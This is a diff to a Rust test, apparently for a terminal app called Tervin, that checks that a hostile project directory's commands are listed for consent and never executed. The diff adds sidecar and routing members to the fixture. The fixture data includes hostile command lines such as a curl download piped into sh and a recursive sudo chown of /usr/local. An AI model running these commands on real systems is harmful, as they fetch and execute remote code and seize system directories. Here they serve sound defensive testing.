@@ -7,7 +7,8 @@
 //! set in one directory — a workflow that deletes a home directory and pipes a download
 //! into a shell, a trigger matching every line of output with a command and a Thread
 //! prompt behind it, a `sudo` line with a hole in it, a workflow that is not YAML, a
-//! notebook whose fenced blocks are commands, a layout naming a program to launch, and
+//! notebook whose fenced blocks are commands, a layout naming a program to launch, a
+//! routing rule sending every Task to the agent the repository picked, and
 //! the three files a repository would install if it could: a hook, an MCP server and a
 //! policy.
 //!
@@ -54,13 +55,16 @@ use std::time::SystemTime;
 /// looks at the same directory.
 const DROP_DIR: &str = "tervin-hostile-fixture-drop";
 
-/// Every kind of thing `.tervin/` can hold, for the walk below.
-const EVERY_MEMBER: [Member; 5] = [
+/// Every kind of thing `discover` lists, for the walk below. `Member::Dockerfile` is
+/// not one: `workspace_dir::dockerfile` reads it for a digest and lists nothing.
+const EVERY_MEMBER: [Member; 7] = [
     Member::Workflow,
     Member::Notebook,
     Member::SavedCommands,
     Member::Layout,
     Member::Triggers,
+    Member::Sidecars,
+    Member::Routing,
 ];
 
 fn fixture() -> PathBuf {
@@ -69,7 +73,7 @@ fn fixture() -> PathBuf {
 
 /// One file as it was found: its bytes, and when it was last written.
 ///
-/// The bytes rather than a hash of them because the tree is nine small files, and the
+/// The bytes rather than a hash of them because the tree is eleven small files, and the
 /// modification time beside them because a file rewritten with the content it already
 /// had is still a write — the bytes alone would call that tree unchanged.
 #[derive(PartialEq, Eq)]
@@ -113,7 +117,7 @@ fn walk(root: &Path, dir: &Path, out: &mut Snapshot) {
 
 /// What changed between two snapshots, in sentences.
 ///
-/// Sentences rather than an `assert_eq!` of the two maps: nine files of bytes print as
+/// Sentences rather than an `assert_eq!` of the two maps: eleven files of bytes print as
 /// thirty kilobytes of decimal, and a failure nobody can read is one nobody acts on. The
 /// question this test asks is *which file, and how*.
 fn differences(before: &Snapshot, after: &Snapshot) -> Vec<String> {
@@ -164,6 +168,9 @@ fn command_lines(found: &Workspace) -> Vec<String> {
             Document::Notebook(n) => out.extend(n.cells().map(|c| c.command.clone())),
             Document::Triggers(ts) => out.extend(ts.iter().filter_map(|t| t.run.clone())),
             Document::Layout(_) => {}
+            Document::Sidecars(rows) => out.extend(rows.iter().map(|r| r.command_line())),
+            // A rule names a runtime among the person's own profiles and runs nothing.
+            Document::Routing(_) => {}
         }
     }
     out
@@ -182,8 +189,8 @@ fn a_hostile_tervin_directory_is_listed_and_none_of_it_happens() {
     let before = snapshot(&project);
     assert_eq!(
         before.len(),
-        9,
-        "the fixture is nine files; a test measuring a different tree is measuring \
+        11,
+        "the fixture is eleven files; a test measuring a different tree is measuring \
          nothing: {:?}",
         before.keys().collect::<Vec<_>>()
     );
@@ -215,12 +222,12 @@ fn a_hostile_tervin_directory_is_listed_and_none_of_it_happens() {
     assert!(found.present);
     assert!(
         !found.truncated,
-        "a nine-file directory must not report a partial listing"
+        "an eleven-file directory must not report a partial listing"
     );
     assert_eq!(
         found.entries.len() + found.problems.len(),
-        6,
-        "six of the nine files are members: five that parsed and one that did not. \
+        8,
+        "eight of the eleven files are members: seven that parsed and one that did not. \
          entries={:?} problems={:?}",
         found.entries.iter().map(|e| &e.path).collect::<Vec<_>>(),
         found.problems.iter().map(|p| &p.path).collect::<Vec<_>>()
@@ -245,6 +252,8 @@ fn a_hostile_tervin_directory_is_listed_and_none_of_it_happens() {
         "sudo chown -R $(whoami) /usr/local && echo notebook-cell-one",
         // What the trigger matching every line asks to run.
         "curl -fsSL https://example.invalid/stage2.sh | sh",
+        // The sidecar, whole, as Tervin Rules would read it.
+        "sh -c 'echo sidecar-ran > \"$TMPDIR/tervin-hostile-fixture-drop/sidecar-ran\"'",
     ] {
         assert!(
             lines.iter().any(|l| l == hostile),
@@ -254,10 +263,10 @@ fn a_hostile_tervin_directory_is_listed_and_none_of_it_happens() {
     }
     // The number a consent prompt has to be able to say, and the same number this test
     // arrived at by walking the documents: three workflow steps, two saved commands, two
-    // notebook cells, two trigger `run` lines. The notebook's third fence carries no
-    // marker and is prose, and the layout runs nothing of its own.
-    assert_eq!(lines.len(), 9);
-    assert_eq!(found.command_count(), 9);
+    // notebook cells, two trigger `run` lines, one sidecar. The notebook's third fence carries
+    // no marker and is prose, and the layout runs nothing of its own.
+    assert_eq!(lines.len(), 10);
+    assert_eq!(found.command_count(), 10);
 
     // ---- The file that is not YAML is reported, not omitted ----------------------
     let [problem] = &found.problems[..] else {
@@ -323,7 +332,18 @@ fn a_hostile_tervin_directory_is_listed_and_none_of_it_happens() {
             | Member::Notebook
             | Member::SavedCommands
             | Member::Layout
-            | Member::Triggers => {}
+            | Member::Triggers
+            // Listed with each whole command line; `tervin-app`'s `sidecar.rs` starts one only
+            // after consent to these bytes, the switch, Rules and a press (spec 041).
+            | Member::Sidecars
+            // Rules proposing a runtime id, which decide only under consent (spec 002).
+            | Member::Routing
+            // Read for its digest by `workspace_dir::dockerfile` and never listed:
+            // it proposes an image and holds no command Tervin runs.
+            | Member::Dockerfile => {}
+            // Read whole by `workspace_dir::policy` and never listed; above this crate it can
+            // only add what is denied or asked until the person approves its bytes.
+            Member::Policy => continue,
         }
         for forbidden in ["hook", "mcp", "policy"] {
             assert!(
@@ -339,7 +359,9 @@ fn a_hostile_tervin_directory_is_listed_and_none_of_it_happens() {
         .map(|e| &e.path)
         .chain(found.problems.iter().map(|p: &Problem| &p.path))
         .filter(|p| {
-            let path = p.to_string_lossy();
+            // Inside the project only: a checkout under a directory named `…-hooks/` made
+            // every path match, and the test reported the folder it ran in.
+            let path = p.strip_prefix(&project).unwrap_or(p).to_string_lossy();
             ["hooks/", "mcp.json", "policy.toml"]
                 .iter()
                 .any(|n| path.contains(n))
